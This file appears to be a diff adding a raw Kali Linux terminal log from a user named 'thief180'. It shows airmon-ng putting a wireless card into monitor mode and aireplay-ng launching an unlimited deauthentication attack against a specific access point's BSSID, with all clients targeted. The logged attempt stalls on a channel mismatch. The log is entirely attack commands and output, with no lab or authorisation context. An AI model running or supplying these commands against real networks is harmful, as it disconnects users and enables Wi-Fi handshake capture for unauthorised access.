@@ -1,0 +1,23 @@
+└─$ sudo airmon-ng start wlan0 6
+
+Found 2 processes that could cause trouble.
+Kill them using 'airmon-ng check kill' before putting
+the card in monitor mode, they will interfere by changing channels
+and sometimes putting the interface back in managed mode
+
+    PID Name
+    559 NetworkManager
+    680 wpa_supplicant
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           ath9k_htc       Qualcomm Atheros Communications AR9271 802.11n
+                (mac80211 monitor mode already enabled for [phy0]wlan0 on [phy0]6)
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
+└─$ sudo aireplay-ng --deauth 0 -a 9A:5C:98:57:19:DC -c FF:FF:FF:FF:FF:FF wlan0
+
+21:18:38  Waiting for beacon frame (BSSID: 9A:5C:98:57:19:DC) on channel 3
+21:18:43  wlan0 is on channel 3, but the AP uses channel 6
+                                                                                                                                                                                                                                            
+┌──(thief180㉿kali)-[~]
